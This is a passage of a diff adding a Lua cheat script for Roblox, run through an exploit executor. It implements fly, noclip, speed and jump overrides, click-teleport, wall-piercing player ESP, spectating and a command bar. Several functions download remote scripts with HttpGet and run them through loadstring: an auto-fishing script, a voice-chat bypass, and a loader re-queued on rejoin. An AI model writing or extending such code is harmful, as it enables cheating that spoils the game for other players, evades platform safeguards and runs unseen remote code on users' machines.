+		tabData.Button.BackgroundTransparency = isSelected and math.clamp(Config.Menu.Transparency * 0.7, 0, 0.85) or 1
+		tabData.Label.TextColor3 = isSelected and THEME.TextMain or THEME.TextSub
+		tabData.Icon.TextColor3 = isSelected and THEME.AccentBar or THEME.TextSub
+	end
+end
+
+refreshGUIState = function(instantSwitches)
+	for actionName, btn in pairs(UIRefs.KeyBtns) do
+		styleKeyPill(btn, actionName)
+	end
+
+	updateSwitchVisual(UIRefs.Switches.Freecam, Config.Freecam.Enabled, instantSwitches)
+	updateSwitchVisual(UIRefs.Switches.Fly, Config.Fly.Enabled, instantSwitches)
+	updateSwitchVisual(UIRefs.Switches.NoClip, Config.NoClip.Enabled, instantSwitches)
+	updateSwitchVisual(UIRefs.Switches.WalkSpeed, Config.Movement.WalkSpeedEnabled, instantSwitches)
+	updateSwitchVisual(UIRefs.Switches.JumpPower, Config.Movement.JumpPowerEnabled, instantSwitches)
+	updateSwitchVisual(UIRefs.Switches.ESP, Config.ESP.Enabled, instantSwitches)
+	updateSwitchVisual(UIRefs.Switches.Chams, Config.ESP.Chams, instantSwitches)
+	updateSwitchVisual(UIRefs.Switches.DisplayName, Config.ESP.ShowDisplayName, instantSwitches)
+	updateSwitchVisual(UIRefs.Switches.Username, Config.ESP.ShowUsername, instantSwitches)
+	updateSwitchVisual(UIRefs.Switches.HideGUIsV1, Config.HideGUIs.Mode == "V1", instantSwitches)
+	updateSwitchVisual(UIRefs.Switches.HideGUIsV2, Config.HideGUIs.Mode == "V2", instantSwitches)
+
+	if UIRefs.FreecamSpeedSync then UIRefs.FreecamSpeedSync() end
+	if UIRefs.FlySpeedSync then UIRefs.FlySpeedSync() end
+	if UIRefs.WalkSpeedSync then UIRefs.WalkSpeedSync() end
+	if UIRefs.JumpPowerSync then UIRefs.JumpPowerSync() end
+
+	if UIRefs.StopSpectateBtn then
+		local target = Config.Spectate.TargetPlayer
+		if target then
+			UIRefs.StopSpectateBtn.Visible = true
+			UIRefs.StopSpectateBtn.Text = "Stop Spectate (" .. target.DisplayName .. ")"
+		else
+			UIRefs.StopSpectateBtn.Visible = false
+		end
+	end
+
+	if UIRefs.ClickTPStatus then
+		UIRefs.ClickTPStatus.Text = Config.ClickTP.HoldingKey and "ClickTP (Active)" or "ClickTP (Hold + Click)"
+		UIRefs.ClickTPStatus.TextColor3 = Config.ClickTP.HoldingKey and THEME.AccentBar or THEME.TextMain
+	end
+
+	local colEntry = palette[Config.ESP.ColorIndex] or palette[1]
+	if UIRefs.ColorLabel then
+		UIRefs.ColorLabel.Text = colEntry.name
+	end
+	if UIRefs.ColorSwatch then
+		UIRefs.ColorSwatch.BackgroundColor3 = colEntry.color
+	end
+
+	for idx, opt in ipairs(UIRefs.ColorOptionRows) do
+		local selected = (idx == Config.ESP.ColorIndex)
+		opt.Row.BackgroundColor3 = selected and THEME.TabActiveBg or THEME.DropdownBg
+		opt.NameLabel.TextColor3 = selected and THEME.TextMain or THEME.TextSub
+		opt.CheckLabel.Visible = selected
+	end
+
+	if UIRefs.RejoinBtn then
+		UIRefs.RejoinBtn.Text = Config.Rejoining and "Rejoining..." or "Rejoin Server"
+	end
+
+	if UIRefs.PlayerCountVal then
+		UIRefs.PlayerCountVal.Text = tostring(#Players:GetPlayers()) .. " / " .. tostring(Players.MaxPlayers)
+	end
+
+	styleScriptButton(UIRefs.AutoFishBtn, Config.AutoFish, "AUTO FISH IDH")
+	if UIRefs.AutoFishBtn and Config.AutoFish.Loaded then
+		UIRefs.AutoFishBtn.Active = false
+		UIRefs.AutoFishBtn.AutoButtonColor = false
+	end
+
+	styleScriptButton(UIRefs.BypassVCBtn, Config.BypassVC, "BYPASS VOICE CHAT")
+	if UIRefs.BypassVCBtn and not Config.BypassVC.Loading then
+		UIRefs.BypassVCBtn.Active = true
+		UIRefs.BypassVCBtn.AutoButtonColor = true
+	end
+end
+
+local function applySearchFilter(query)
+	local q = string.lower(query or "")
+	if q == "" then
+		for _, item in ipairs(UIRefs.SearchableItems) do
+			item.Row.Visible = true
+		end
+		switchTab(activeTab)
+		return
+	end
+
+	local firstMatchedTab = nil
+	for _, item in ipairs(UIRefs.SearchableItems) do
+		local matched = string.find(item.Keywords, q, 1, true) ~= nil
+		item.Row.Visible = matched
+		if matched and not firstMatchedTab then
+			firstMatchedTab = item.Tab
+		end
+	end
+
+	if firstMatchedTab and firstMatchedTab ~= activeTab then
+		switchTab(firstMatchedTab)
+	end
+end
+
+triggerRejoin = function()
+	if Config.Rejoining then return end
+	Config.Rejoining = true
+	refreshGUIState()
+
+	local qFunc = getQueueTeleportFunc()
+	if qFunc then
+		pcall(function()
+			qFunc(RAW_LOADER_CODE)
+		end)
+	end
+
+	task.spawn(function()
+		local ok = pcall(function()
+			if #Players:GetPlayers() <= 1 then
+				TeleportService:Teleport(game.PlaceId, player)
+			else
+				TeleportService:TeleportToPlaceInstance(game.PlaceId, game.JobId, player)
+			end
+		end)
+
+		if not ok then
+			pcall(function()
+				TeleportService:Teleport(game.PlaceId, player)
+			end)
+		end
+
+		task.delay(3, function()
+			Config.Rejoining = false
+			refreshGUIState()
+		end)
+	end)
+end
+
+runAutoFishScript = function()
+	if Config.AutoFish.Loading or Config.AutoFish.Loaded then
+		return
+	end
+
+	Config.AutoFish.Loading = true
+	refreshGUIState()
+
+	task.spawn(function()
+		local ok, err = pcall(function()
+			local source = game:HttpGet(AUTO_FISH_URL)
+			local fn, loadErr = loadstring(source)
+			if not fn then
+				error(loadErr or "Gagal compile script Auto Fish IDH")
+			end
+			fn()
+		end)
+
+		Config.AutoFish.Loading = false
+		if ok then
+			Config.AutoFish.Loaded = true
+		else
+			warn("[Universal Script] Auto Fish IDH Error:", err)
+		end
+		refreshGUIState()
+	end)
+end
+
+runBypassVCScript = function()
+	if Config.BypassVC.Loading then
+		return
+	end
+
+	Config.BypassVC.Loading = true
+	refreshGUIState()
+
+	task.spawn(function()
+		local ok, err = pcall(function()
+			local source = game:HttpGet(BYPASS_VC_URL)
+			local fn, loadErr = loadstring(source)
+			if not fn then
+				error(loadErr or "Gagal compile script Bypass Voice Chat")
+			end
+			fn()
+		end)
+
+		Config.BypassVC.Loading = false
+		if ok then
+			Config.BypassVC.Loaded = true
+		else
+			warn("[Universal Script] Bypass Voice Chat Error:", err)
+		end
+		refreshGUIState()
+	end)
+end
+
+local renderLoopConn = nil
+local steppedLoopConn = nil
+
+local freecamTargetPos = Vector3.zero
+local freecamSmoothPos = Vector3.zero
+local freecamTargetYaw = 0
+local freecamTargetPitch = 0
+local freecamSmoothYaw = 0
+local freecamSmoothPitch = 0
+local savedCameraType = Enum.CameraType.Custom
+local isRotatingFreecam = false
+
+local flyBV = nil
+local flyBG = nil
+
+local function syncActiveLoops()
+	local needRender = Config.Freecam.Enabled or Config.Fly.Enabled
+	if needRender and not renderLoopConn then
+		renderLoopConn = RunService.RenderStepped:Connect(function(dt)
+			if Config.Freecam.Enabled then
+				if isRotatingFreecam and UserInputService.MouseBehavior ~= Enum.MouseBehavior.LockCurrentPosition then
+					UserInputService.MouseBehavior = Enum.MouseBehavior.LockCurrentPosition
+				end
+
+				local lookAlpha = math.clamp(dt * Config.Freecam.LookSmoothness, 0, 1)
+				local moveAlpha = math.clamp(dt * Config.Freecam.MoveSmoothness, 0, 1)
+
+				freecamSmoothYaw += (freecamTargetYaw - freecamSmoothYaw) * lookAlpha
+				freecamSmoothPitch += (freecamTargetPitch - freecamSmoothPitch) * lookAlpha
+
+				local targetRot = CFrame.fromEulerAnglesYXZ(freecamTargetPitch, freecamTargetYaw, 0)
+				local moveDir = Vector3.zero
+
+				if not isUserTyping() then
+					if UserInputService:IsKeyDown(Enum.KeyCode.W) then moveDir += targetRot.LookVector end
+					if UserInputService:IsKeyDown(Enum.KeyCode.S) then moveDir -= targetRot.LookVector end
+					if UserInputService:IsKeyDown(Enum.KeyCode.D) then moveDir += targetRot.RightVector end
+					if UserInputService:IsKeyDown(Enum.KeyCode.A) then moveDir -= targetRot.RightVector end
+					if UserInputService:IsKeyDown(Enum.KeyCode.E) or UserInputService:IsKeyDown(Enum.KeyCode.Space) then
+						moveDir += Vector3.yAxis
+					end
+					if UserInputService:IsKeyDown(Enum.KeyCode.Q) then
+						moveDir -= Vector3.yAxis
+					end
+				end
+
+				local speedMult = 1
+				if not isUserTyping() then
+					if UserInputService:IsKeyDown(Enum.KeyCode.LeftShift) then
+						speedMult = Config.Freecam.FastMultiplier
+					elseif UserInputService:IsKeyDown(Enum.KeyCode.LeftControl) then
+						speedMult = Config.Freecam.SlowMultiplier
+					end
+				end
+
+				if moveDir.Magnitude > 0 then
+					freecamTargetPos += moveDir.Unit * Config.Freecam.Speed * speedMult * dt
+				end
+
+				freecamSmoothPos = freecamSmoothPos:Lerp(freecamTargetPos, moveAlpha)
+				camera.CFrame = CFrame.new(freecamSmoothPos) * CFrame.fromEulerAnglesYXZ(freecamSmoothPitch, freecamSmoothYaw, 0)
+			end
+
+			if Config.Fly.Enabled and flyBV and flyBG then
+				local dir = Vector3.zero
+				local camCF = camera.CFrame
+				if not isUserTyping() then
+					if UserInputService:IsKeyDown(Enum.KeyCode.W) then dir += camCF.LookVector end
+					if UserInputService:IsKeyDown(Enum.KeyCode.S) then dir -= camCF.LookVector end
+					if UserInputService:IsKeyDown(Enum.KeyCode.D) then dir += camCF.RightVector end
+					if UserInputService:IsKeyDown(Enum.KeyCode.A) then dir -= camCF.RightVector end
+					if UserInputService:IsKeyDown(Enum.KeyCode.Space) or UserInputService:IsKeyDown(Enum.KeyCode.E) then
+						dir += Vector3.yAxis
+					end
+					if UserInputService:IsKeyDown(Enum.KeyCode.LeftControl) or UserInputService:IsKeyDown(Enum.KeyCode.Q) then
+						dir -= Vector3.yAxis
+					end
+				end
+
+				flyBV.Velocity = dir.Magnitude > 0 and (dir.Unit * Config.Fly.Speed) or Vector3.zero
+				flyBG.CFrame = camCF
+			end
+		end)
+	elseif not needRender and renderLoopConn then
+		renderLoopConn:Disconnect()
+		renderLoopConn = nil
+	end
+
+	if Config.NoClip.Enabled and not steppedLoopConn then
+		steppedLoopConn = RunService.Stepped:Connect(function()
+			local char = player.Character
+			if not char then return end
+			for _, part in ipairs(char:GetDescendants()) do
+				if part:IsA("BasePart") and part.CanCollide then
+					part.CanCollide = false
+				end
+			end
+		end)
+	elseif not Config.NoClip.Enabled and steppedLoopConn then
+		steppedLoopConn:Disconnect()
+		steppedLoopConn = nil
+	end
+end
+
+setFreecam = function(state)
+	Config.Freecam.Enabled = state
+	local char = getCharacter()
+	local hum = getHumanoid(char)
+	local root = getRoot(char)
+
+	if state then
+		if Config.Spectate.TargetPlayer then
+			stopSpectate()
+		end
+		savedCameraType = camera.CameraType
+		camera.CameraType = Enum.CameraType.Scriptable
+
+		local startPos = camera.CFrame.Position
+		freecamTargetPos = startPos
+		freecamSmoothPos = startPos
+
+		local _, y, x = camera.CFrame:ToEulerAnglesYXZ()
+		freecamTargetYaw = y
+		freecamTargetPitch = x
+		freecamSmoothYaw = y
+		freecamSmoothPitch = x
+
+		if hum then
+			isApplyingCustomStat = true
+			hum.WalkSpeed = 0
+			hum.JumpPower = 0
+			isApplyingCustomStat = false
+		end
+		if root then
+			root.Anchored = true
+		end
+		UserInputService.MouseBehavior = Enum.MouseBehavior.Default
+	else
+		isRotatingFreecam = false
+		camera.CameraType = savedCameraType
+		UserInputService.MouseBehavior = Enum.MouseBehavior.Default
+
+		local rootNow = getRoot(char)
+		local humNow = getHumanoid(char)
+		if rootNow then
+			rootNow.Anchored = false
+		end
+		if humNow then
+			isApplyingCustomStat = true
+			if Config.Movement.WalkSpeedEnabled then
+				humNow.WalkSpeed = Config.Movement.WalkSpeed
+			else
+				humNow.WalkSpeed = serverOriginalWalkSpeed
+			end
+
+			if Config.Movement.JumpPowerEnabled then
+				pcall(function()
+					humNow.UseJumpPower = true
+				end)
+				humNow.JumpPower = Config.Movement.JumpPower
+			else
+				pcall(function()
+					humNow.UseJumpPower = serverOriginalUseJumpPower
+				end)
+				humNow.JumpPower = serverOriginalJumpPower
+			end
+			isApplyingCustomStat = false
+		end
+	end
+
+	syncActiveLoops()
+	refreshGUIState()
+end
+
+local function isClickTPActive()
+	return Config.Keybinds.ClickTP ~= nil and Config.ClickTP.HoldingKey
+end
+
+local function performClickTP()
+	if not isClickTPActive() then return end
+	local char = getCharacter()
+	local root = getRoot(char)
+	if not root then return end
+
+	local mousePos = UserInputService:GetMouseLocation()
+	local ray = camera:ViewportPointToRay(mousePos.X, mousePos.Y)
+
+	local rayParams = RaycastParams.new()
+	rayParams.FilterType = Enum.RaycastFilterType.Exclude
+	rayParams.FilterDescendantsInstances = { char }
+
+	local result = workspace:Raycast(ray.Origin, ray.Direction * 5000, rayParams)
+	if result then
+		root.CFrame = CFrame.new(result.Position + Vector3.new(0, 3, 0))
+	end
+end
+
+local function resetNoClip()
+	local char = player.Character
+	if not char then return end
+	for _, part in ipairs(char:GetDescendants()) do
+		if part:IsA("BasePart") and part.Name ~= "HumanoidRootPart" then
+			part.CanCollide = true
+		end
+	end
+end
+
+setNoClip = function(state)
+	Config.NoClip.Enabled = state
+	if not state then
+		resetNoClip()
+	end
+	syncActiveLoops()
+	refreshGUIState()
+end
+
+stopFly = function()
+	if flyBV then flyBV:Destroy() flyBV = nil end
+	if flyBG then flyBG:Destroy() flyBG = nil end
+	local hum = getHumanoid(player.Character)
+	if hum then
+		hum.PlatformStand = false
+	end
+end
+
+startFly = function()
+	local char = getCharacter()
+	local root = getRoot(char)
+	local hum = getHumanoid(char)
+	if not root or not hum then return end
+
+	stopFly()
+	hum.PlatformStand = true
+
+	flyBV = Instance.new("BodyVelocity")
+	flyBV.MaxForce = Vector3.new(math.huge, math.huge, math.huge)
+	flyBV.Velocity = Vector3.zero
+	flyBV.Parent = root
+
+	flyBG = Instance.new("BodyGyro")
+	flyBG.MaxTorque = Vector3.new(math.huge, math.huge, math.huge)
+	flyBG.P = 9000
+	flyBG.CFrame = camera.CFrame
+	flyBG.Parent = root
+end
+
+setFly = function(state)
+	Config.Fly.Enabled = state
+	if state then
+		startFly()
+		setNoClip(true)
+	else
+		stopFly()
+		setNoClip(false)
+	end
+	syncActiveLoops()
+	refreshGUIState()
+end
+
+local espObjects = {}
+
+local function clearESPForPlayer(targetPlayer)
+	local data = espObjects[targetPlayer]
+	if data then
+		if data.Highlight then data.Highlight:Destroy() end
+		if data.Billboard then data.Billboard:Destroy() end
+		espObjects[targetPlayer] = nil
+	end
+end
+
+clearAllESP = function()
+	for plr in pairs(espObjects) do
+		clearESPForPlayer(plr)
+	end
+end
+
+local function updateESPVisuals(targetPlayer)
+	local data = espObjects[targetPlayer]
+	if not data then return end
+
+	if data.Highlight then
+		data.Highlight.Enabled = Config.ESP.Enabled and Config.ESP.Chams
+		data.Highlight.FillColor = Config.ESP.ChamsColor
+		data.Highlight.OutlineColor = Config.ESP.ChamsColor
+	end
+
+	local showDisp = Config.ESP.Enabled and Config.ESP.ShowDisplayName
+	local showUser = Config.ESP.Enabled and Config.ESP.ShowUsername
+
+	if data.DisplayLabel then
+		data.DisplayLabel.Visible = showDisp
+		data.DisplayLabel.Text = targetPlayer.DisplayName
+		data.DisplayLabel.TextColor3 = Config.ESP.DisplayNameColor
+	end
+
+	if data.UserLabel then
+		data.UserLabel.Visible = showUser
+		data.UserLabel.Text = "@" .. targetPlayer.Name
+		data.UserLabel.TextColor3 = Config.ESP.UsernameColor
+	end
+
+	if data.Billboard then
+		data.Billboard.Enabled = showDisp or showUser
+	end
+end
+
+local function attachESP(targetPlayer)
+	if targetPlayer == player then return end
+	clearESPForPlayer(targetPlayer)
+
+	local char = targetPlayer.Character
+	if not char then return end
+	local anchor = char:FindFirstChild("Head") or char:FindFirstChild("HumanoidRootPart") or char:FindFirstChildWhichIsA("BasePart")
+	if not anchor then return end
+
+	local highlight = Instance.new("Highlight")
+	highlight.Name = "CustomESP_Chams"
+	highlight.Adornee = char
+	highlight.FillTransparency = 0.5
+	highlight.OutlineTransparency = 0
+	highlight.DepthMode = Enum.HighlightDepthMode.AlwaysOnTop
+	highlight.FillColor = Config.ESP.ChamsColor
+	highlight.OutlineColor = Config.ESP.ChamsColor
+	highlight.Parent = char
+
+	local billboard = Instance.new("BillboardGui")
+	billboard.Name = "CustomESP_Tag"
+	billboard.Adornee = anchor
+	billboard.Size = UDim2.new(0, 220, 0, 48)
+	billboard.StudsOffset = Vector3.new(0, 3, 0)
+	billboard.MaxDistance = math.huge
+	billboard.AlwaysOnTop = true
+	billboard.Parent = anchor
+
+	local listLayout = Instance.new("UIListLayout")
+	listLayout.FillDirection = Enum.FillDirection.Vertical
+	listLayout.HorizontalAlignment = Enum.HorizontalAlignment.Center
+	listLayout.VerticalAlignment = Enum.VerticalAlignment.Center
+	listLayout.SortOrder = Enum.SortOrder.LayoutOrder
+	listLayout.Parent = billboard
+
+	local displayLabel = Instance.new("TextLabel")
+	displayLabel.Name = "DisplayNameLabel"
+	displayLabel.LayoutOrder = 1
+	displayLabel.Size = UDim2.new(1, 0, 0, 20)
+	displayLabel.BackgroundTransparency = 1
+	displayLabel.TextColor3 = Config.ESP.DisplayNameColor
+	displayLabel.TextStrokeTransparency = 0.15
+	displayLabel.Font = Enum.Font.GothamBold
+	displayLabel.TextSize = 14
+	displayLabel.TextScaled = false
+	displayLabel.Parent = billboard
+
+	local userLabel = Instance.new("TextLabel")
+	userLabel.Name = "UsernameLabel"
+	userLabel.LayoutOrder = 2
+	userLabel.Size = UDim2.new(1, 0, 0, 16)
+	userLabel.BackgroundTransparency = 1
+	userLabel.TextColor3 = Config.ESP.UsernameColor
+	userLabel.TextStrokeTransparency = 0.2
+	userLabel.Font = Enum.Font.Gotham
+	userLabel.TextSize = 12
+	userLabel.TextScaled = false
+	userLabel.Parent = billboard
+
+	espObjects[targetPlayer] = {
+		Highlight = highlight,
+		Billboard = billboard,
+		DisplayLabel = displayLabel,
+		UserLabel = userLabel,
+	}
+	updateESPVisuals(targetPlayer)
+end
+
+refreshAllESP = function()
+	for _, plr in ipairs(Players:GetPlayers()) do
+		if plr ~= player then
+			if not espObjects[plr] and plr.Character then
+				attachESP(plr)
+			else
+				updateESPVisuals(plr)
+			end
+		end
+	end
+end
+
+setESP = function(state)
+	Config.ESP.Enabled = state
+	if state then
+		refreshAllESP()
+	else
+		clearAllESP()
+	end
+	refreshGUIState()
+end
+
+for _, plr in ipairs(Players:GetPlayers()) do
+	if plr ~= player then
+		plr.CharacterAdded:Connect(function()
+			task.wait(0.2)
+			if Config.ESP.Enabled then
+				attachESP(plr)
+			end
+		end)
+	end
+end
+
+Players.PlayerAdded:Connect(function(plr)
+	if UIRefs.PlayerCountVal then
+		UIRefs.PlayerCountVal.Text = tostring(#Players:GetPlayers()) .. " / " .. tostring(Players.MaxPlayers)
+	end
+	if isPlayerPickerOpen and refreshPlayerPickerList then
+		refreshPlayerPickerList()
+	end
+	plr.CharacterAdded:Connect(function()
+		task.wait(0.2)
+		if Config.ESP.Enabled then
+			attachESP(plr)
+		end
+	end)
+end)
+
+Players.PlayerRemoving:Connect(function(plr)
+	clearESPForPlayer(plr)
+	if Config.Spectate.TargetPlayer == plr then
+		stopSpectate()
+	end
+	task.defer(function()
+		if UIRefs.PlayerCountVal then
+			UIRefs.PlayerCountVal.Text = tostring(#Players:GetPlayers()) .. " / " .. tostring(Players.MaxPlayers)
+		end
+		if isPlayerPickerOpen and refreshPlayerPickerList then
+			refreshPlayerPickerList()
+		end
+	end)
+end)
+
+local CommandList = {
+	{
+		name = "teleport",
+		aliases = { "goto", "tp" },
+		arg = "player",
+		desc = "Teleport to player",
+		hasPlayerTarget = true,
+		exec = function(arg)
+			local target = findPlayerByQuery(arg)
+			if target then
+				teleportToPlayer(target)
+			end
+		end,
+	},
+	{
+		name = "spectate",
+		aliases = { "spec", "view" },
+		arg = "player",
+		desc = "Spectate player",
+		hasPlayerTarget = true,
+		exec = function(arg)
+			local target = findPlayerByQuery(arg)
+			if target then
+				spectatePlayer(target)
+			end
+		end,
+	},
+	{
+		name = "unspectate",
+		aliases = { "unspec", "unview" },
+		arg = "",
+		desc = "Stop spectating player",
+		exec = function()
+			stopSpectate()
+		end,
+	},
+	{
+		name = "freecam",
+		aliases = { "fc" },
+		arg = "[speed]",
+		desc = "Toggle freecam or set speed",
+		exec = function(arg)
+			local num = tonumber(arg)
+			if num then
+				Config.Freecam.Speed = math.clamp(num, 5, 250)
+				if not Config.Freecam.Enabled then setFreecam(true) else refreshGUIState() end
+			else
+				setFreecam(not Config.Freecam.Enabled)
+			end
+		end,
+	},
+	{
+		name = "fly",
+		aliases = {},
+		arg = "[speed]",
+		desc = "Toggle fly or set speed",
+		exec = function(arg)
+			local num = tonumber(arg)
+			if num then
+				Config.Fly.Speed = math.clamp(num, 10, 300)
+				if not Config.Fly.Enabled then setFly(true) else refreshGUIState() end
+			else
+				setFly(not Config.Fly.Enabled)
+			end
+		end,
+	},
+	{
+		name = "noclip",
+		aliases = { "nc" },
+		arg = "",
+		desc = "Toggle noclip",
+		exec = function()
+			setNoClip(not Config.NoClip.Enabled)
+		end,
+	},
+	{
+		name = "walkspeed",
+		aliases = { "ws", "speed" },
+		arg = "[number / off]",
+		desc = "Set walk speed or toggle on/off",
+		exec = function(arg)
+			local low = string.lower(arg or "")
+			if low == "off" or low == "false" or low == "0" then
+				setWalkSpeedEnabled(false)
+			elseif low == "on" or low == "true" then
+				setWalkSpeedEnabled(true)
+			else
+				local num = tonumber(arg)
+				if num then
+					Config.Movement.WalkSpeed = math.clamp(num, 1, 250)
+					setWalkSpeedEnabled(true)
+				else
+					setWalkSpeedEnabled(not Config.Movement.WalkSpeedEnabled)
+				end
+			end
+		end,
+	},
+	{
+		name = "jumppower",
+		aliases = { "jp" },
+		arg = "[number / off]",
+		desc = "Set jump power or toggle on/off",
+		exec = function(arg)
+			local low = string.lower(arg or "")
+			if low == "off" or low == "false" or low == "0" then
+				setJumpPowerEnabled(false)
+			elseif low == "on" or low == "true" then
+				setJumpPowerEnabled(true)
+			else
+				local num = tonumber(arg)
+				if num then
+					Config.Movement.JumpPower = math.clamp(num, 10, 350)
+					setJumpPowerEnabled(true)
+				else
+					setJumpPowerEnabled(not Config.Movement.JumpPowerEnabled)
+				end
+			end
+		end,
+	},
+	{
+		name = "esp",
+		aliases = {},
+		arg = "",
+		desc = "Toggle player ESP",
+		exec = function()
+			setESP(not Config.ESP.Enabled)
+		end,
+	},
+	{
+		name = "hideguis",
+		aliases = { "hidegui" },
+		arg = "[v1 / v2 / off]",
+		desc = "Toggle Hide GUIs v1 (All) or v2 (Server)",
+		exec = function(arg)
+			local low = string.lower(arg or "")
+			if low == "v1" or low == "1" or low == "all" then
+				setHideGUIsMode("V1")
+			elseif low == "v2" or low == "2" or low == "server" then
+				setHideGUIsMode("V2")
+			elseif low == "off" or low == "none" then
+				setHideGUIsMode("None")
+			else
+				setHideGUIsMode(Config.HideGUIs.Mode == "None" and "V1" or "None")
+			end
+		end,
+	},
+	{
+		name = "rejoin",
+		aliases = { "rj" },
+		arg = "",
+		desc = "Rejoin current server",
+		exec = function()
+			triggerRejoin()
+		end,
+	},
+	{
+		name = "autofish",
+		aliases = {},
+		arg = "",
+		desc = "Inject Auto Fish IDH script",
+		exec = function()
+			runAutoFishScript()
+		end,
+	},
+	{
+		name = "bypassvc",
+		aliases = { "vc" },
+		arg = "",
+		desc = "Inject Bypass Voice Chat script",
+		exec = function()
+			runBypassVCScript()
+		end,
+	},
+	{
+		name = "reset",
+		aliases = {},
+		arg = "",
+		desc = "Reset all movement stats to default",
+		exec = function()
+			resetCharacterAndStats()
+		end,
+	},
+}
+
+local function getMatchedCommands(rawText)
+	local trimmed = (rawText or ""):gsub("^%s+", "")
+	local firstWord = string.lower(trimmed:match("^(%S+)") or "")
+	local matches = {}
+
+	for _, cmd in ipairs(CommandList) do
+		local displayWord = cmd.name
+		local matched = false
+
+		if firstWord == "" then
+			matched = true
+			displayWord = cmd.name
+		else
+			if string.sub(cmd.name, 1, #firstWord) == firstWord or string.find(cmd.name, firstWord, 1, true) then
+				matched = true
+				displayWord = cmd.name
+			else
+				for _, al in ipairs(cmd.aliases) do
+					if string.sub(al, 1, #firstWord) == firstWord or string.find(al, firstWord, 1, true) then
+						matched = true
+						displayWord = al
+						break
+					end
+				end
+			end
+		end
+
+		if matched then
+			table.insert(matches, {
+				Cmd = cmd,
+				DisplayWord = displayWord,
+			})
+		end
+	end
+
+	return matches
+end
+
+local function executeCommandText(rawText)
+	local trimmed = (rawText or ""):gsub("^%s+", ""):gsub("%s+$", "")
+	if trimmed == "" then return end
+
+	local cmdToken, restArg = trimmed:match("^(%S+)%s*(.*)$")
+	local lowToken = string.lower(cmdToken or "")
+
+	for _, cmd in ipairs(CommandList) do
+		if cmd.name == lowToken then
+			cmd.exec(restArg)
+			return
+		end
+		for _, al in ipairs(cmd.aliases) do
+			if al == lowToken then
+				cmd.exec(restArg)
+				return
+			end
+		end
+	end
+
+	local matches = getMatchedCommands(trimmed)
+	if #matches > 0 then
+		matches[1].Cmd.exec(restArg)
+	end
+end
+
+local function startKeybindCapture(actionName)
+	listeningKeybindAction = actionName
+	refreshGUIState()
+end
+
+local function addCorner(inst, radius)
+	local c = Instance.new("UICorner")
+	c.CornerRadius = UDim.new(0, radius or 8)
+	c.Parent = inst
+	return c
+end
+
+local function addStroke(inst, color, thickness)
+	local s = Instance.new("UIStroke")
+	s.Color = color or THEME.Stroke
+	s.Thickness = thickness or 1
+	s.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+	s.Parent = inst
+	return s
+end
+
+local function registerTransparent(obj, factor)
+	table.insert(UIRefs.TransparentTargets, {
+		Obj = obj,
+		Factor = factor or 1.0,
+	})
+end
+
+local function makeDraggableLogo(logoBtn, onClick)
+	local dragging = false
+	local moved = false
+	local dragStart = Vector2.zero
+	local startPos = UDim2.new()
+
+	logoBtn.InputBegan:Connect(function(input)
+		if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+			dragging = true
+			moved = false
+			dragStart = Vector2.new(input.Position.X, input.Position.Y)
+			startPos = logoBtn.Position
+		end
+	end)
+
+	UserInputService.InputChanged:Connect(function(input)
+		if dragging and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
+			local delta = Vector2.new(input.Position.X, input.Position.Y) - dragStart
+			if delta.Magnitude > 6 then
+				moved = true
+			end
+			logoBtn.Position = UDim2.new(
+				startPos.X.Scale,
+				startPos.X.Offset + delta.X,
+				startPos.Y.Scale,
+				startPos.Y.Offset + delta.Y
+			)
+		end
+	end)
+
+	UserInputService.InputEnded:Connect(function(input)
+		if dragging and (input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch) then
+			dragging = false
+			if not moved and onClick then
+				onClick()
+			end
+		end
+	end)
+end
+
+local function createCommandBarGUI(parentGui)
+	local existingCmd = parentGui and parentGui:FindFirstChild("ExecutorCommandBarGui")
+	if existingCmd then
+		existingCmd:Destroy()
+	end
+
+	local cmdGui = Instance.new("ScreenGui")
+	cmdGui.Name = "ExecutorCommandBarGui"
+	cmdGui.ResetOnSpawn = false
+	cmdGui.IgnoreGuiInset = true
+	cmdGui.DisplayOrder = 1000000
+	cmdGui.Enabled = false
+	cmdGui.Parent = parentGui
+	UIRefs.CommandScreenGui = cmdGui
+
+	local holder = Instance.new("Frame")
+	holder.Size = UDim2.new(0, 440, 0, 290)
+	holder.AnchorPoint = Vector2.new(0.5, 0)
+	holder.Position = UDim2.new(0.5, 0, 0, 38)
+	holder.BackgroundTransparency = 1
+	holder.Parent = cmdGui
+
+	local inputPill = Instance.new("Frame")
+	inputPill.Size = UDim2.new(1, 0, 0, 48)
+	inputPill.BackgroundColor3 = Color3.fromRGB(16, 18, 22)
+	inputPill.BackgroundTransparency = 0.14
+	inputPill.BorderSizePixel = 0
+	inputPill.Parent = holder
+	addCorner(inputPill, 24)
+	addStroke(inputPill, Color3.fromRGB(52, 58, 70), 1)
+
+	local arrowCircle = Instance.new("Frame")
+	arrowCircle.Size = UDim2.new(0, 24, 0, 24)
+	arrowCircle.Position = UDim2.new(0, 14, 0.5, -12)
+	arrowCircle.BackgroundColor3 = Color3.fromRGB(232, 236, 242)
+	arrowCircle.BorderSizePixel = 0
+	arrowCircle.Parent = inputPill
+	addCorner(arrowCircle, 12)
+
+	local arrowGlyph = Instance.new("TextLabel")
+	arrowGlyph.Size = UDim2.new(1, 0, 1, 0)
+	arrowGlyph.BackgroundTransparency = 1
+	arrowGlyph.Text = "→"
+	arrowGlyph.TextColor3 = Color3.fromRGB(16, 18, 22)
+	arrowGlyph.Font = Enum.Font.GothamBlack
+	arrowGlyph.TextSize = 14
+	arrowGlyph.Parent = arrowCircle
+
+	local cmdInput = Instance.new("TextBox")
+	cmdInput.Size = UDim2.new(1, -86, 1, 0)
+	cmdInput.Position = UDim2.new(0, 48, 0, 0)
+	cmdInput.BackgroundTransparency = 1
+	cmdInput.PlaceholderText = "Type command (e.g. goto, spec, fly, ws 50)..."
+	cmdInput.PlaceholderColor3 = Color3.fromRGB(115, 122, 136)
+	cmdInput.Text = ""
+	cmdInput.TextColor3 = Color3.fromRGB(245, 247, 252)
+	cmdInput.Font = Enum.Font.GothamMedium
+	cmdInput.TextSize = 16
+	cmdInput.TextXAlignment = Enum.TextXAlignment.Left
+	cmdInput.ClearTextOnFocus = false
+	cmdInput.Parent = inputPill
+	UIRefs.CommandInput = cmdInput
+
+	local closePillBtn = Instance.new("TextButton")
+	closePillBtn.Size = UDim2.new(0, 24, 0, 24)
